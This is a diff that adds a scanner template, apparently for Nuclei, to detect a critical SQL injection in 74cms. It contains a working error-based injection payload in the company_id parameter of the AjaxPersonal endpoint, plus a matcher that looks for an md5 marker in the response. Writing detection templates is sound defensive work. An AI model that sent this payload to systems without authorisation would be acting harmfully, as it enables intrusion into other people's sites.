@@ -1,0 +1,20 @@
+id: 74cms-sqli
+info:
+  name: 74cms Sql Injection
+  severity: critical
+  tags:
+  - 74cms
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?m=&c=AjaxPersonal&a=company_focus&company_id[0]=match&company_id[1][0]=test") and extractvalue(1,concat(0x7e,md5({{num}})))
+    -- a'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5({{num}})}}'
